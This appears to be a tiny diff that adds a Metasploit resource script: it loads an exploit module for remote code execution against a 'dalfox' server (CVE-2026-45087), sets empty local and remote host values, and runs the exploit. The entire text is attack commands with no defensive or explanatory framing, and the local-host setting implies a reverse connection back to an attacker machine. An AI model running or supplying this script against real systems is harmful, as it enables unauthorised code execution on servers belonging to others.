@@ -1,0 +1,4 @@
+use exploit/linux/http/dalfox_server_rce_cve_2026_45087
+ set lhost 
+set rhost 
+run
